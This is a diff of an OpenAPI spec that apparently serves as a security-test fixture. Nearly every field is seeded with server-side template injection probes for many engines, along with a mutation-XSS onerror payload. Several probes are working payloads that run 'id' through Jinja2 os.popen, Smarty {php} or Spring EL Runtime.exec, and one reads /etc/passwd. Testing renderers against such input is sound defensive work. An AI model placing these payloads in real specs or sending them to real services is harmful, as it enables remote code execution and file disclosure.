@@ -1,6 +1,140 @@
-  openapi: 3.0.0
-  info:
-    version: 1.0.0
-    title: DOM XSS
-    description: '<form><math><mtext></form><form><mglyph><style></math><iframe src="https://127.0.0.1:8080">'
-  paths: {}
+openapi: 3.0.0
+info:
+  version: 1.0.0
+  title: "{{7*7}}"
+  description: '<form><math><mtext></form><form><mglyph><style></math><img src onerror=alert(document.domain)>'
+  contact:
+    name: "${7*7}"
+    email: "{{7*7}}@test.com"
+    url: "http://localhost/{{7*7}}"
+  license:
+    name: "#{7*7}"
+servers:
+  - url: http://localhost
+    description: "{{config}}"
+    variables:
+      base:
+        default: "{{7*7}}"
+externalDocs:
+  description: "<%= 7*7 %>"
+  url: http://localhost
+paths:
+  /test:
+    get:
+      summary: "{{7*7}}"
+      description: "${{7*7}}"
+      operationId: "{{config.__class__.__mro__[1].__subclasses__()}}"
+      tags:
+        - "{{7*'7'}}"
+      parameters:
+        - name: "{{7*7}}"
+          in: query
+          description: "{{''.__class__.__mro__[1].__subclasses__()}}"
+          schema:
+            type: string
+            default: "{{7*7}}"
+            example: "{{config.items()}}"
+            enum:
+              - "{{7*7}}"
+              - "${7*7}"
+              - "#{7*7}"
+              - "<%= 7*7 %>"
+              - "{{= 7*7}}"
+              - "{php}echo 7*7;{/php}"
+              - "{{7*'7'}}"
+              - "#{T(java.lang.Runtime).getRuntime()}"
+      responses:
+        '200':
+          description: "{{7*7}}"
+          headers:
+            X-Test:
+              description: "{{7*7}}"
+              schema:
+                type: string
+          content:
+            application/json:
+              schema:
+                type: object
+                properties:
+                  result:
+                    type: string
+                    example: "{{7*7}}"
+                    description: "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}"
+              examples:
+                ssti:
+                  summary: "{{7*7}}"
+                  value:
+                    result: "{{7*7}}"
+    post:
+      summary: "{{dump(app)}}"
+      requestBody:
+        description: "{{self._TemplateReference__context}}"
+        content:
+          application/json:
+            schema:
+              type: object
+              properties:
+                name:
+                  type: string
+                  example: "{{7*7}}"
+                email:
+                  type: string
+                  example: "${T(java.lang.Runtime).getRuntime().exec('id')}"
+                template:
+                  type: string
+                  example: "{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}"
+                data:
+                  type: string
+                  example: "{{request|attr('application')|attr('\\x5f\\x5fglobals\\x5f\\x5f')}}"
+  /ssti/{input}:
+    get:
+      summary: path param ssti
+      parameters:
+        - name: input
+          in: path
+          required: true
+          schema:
+            type: string
+            example: "{{7*7}}"
+components:
+  schemas:
+    SSTIModel:
+      type: object
+      properties:
+        payload:
+          type: string
+          description: "{{cycler.__init__.__globals__.os.popen('id').read()}}"
+          example: "{{7*7}}"
+        jinja2:
+          type: string
+          example: "{{7*7}}"
+        twig:
+          type: string
+          example: "{{7*'7'}}"
+        freemarker:
+          type: string
+          example: "${7*7}"
+        mako:
+          type: string
+          example: "${7*7}"
+        erb:
+          type: string
+          example: "<%= 7*7 %>"
+        smarty:
+          type: string
+          example: "{php}echo `id`;{/php}"
+        velocity:
+          type: string
+          example: "#set($x=7*7)${x}"
+        spring_el:
+          type: string
+          example: "#{T(java.lang.Runtime).getRuntime().exec('id')}"
+        pebble:
+          type: string
+          example: "{% set cmd = 'id' %}{{ cmd }}"
+        dot:
+          type: string
+          example: "{{= 7*7}}"
+        nunjucks:
+          type: string
+          example: "{{range.constructor('return 7*7')()}}"
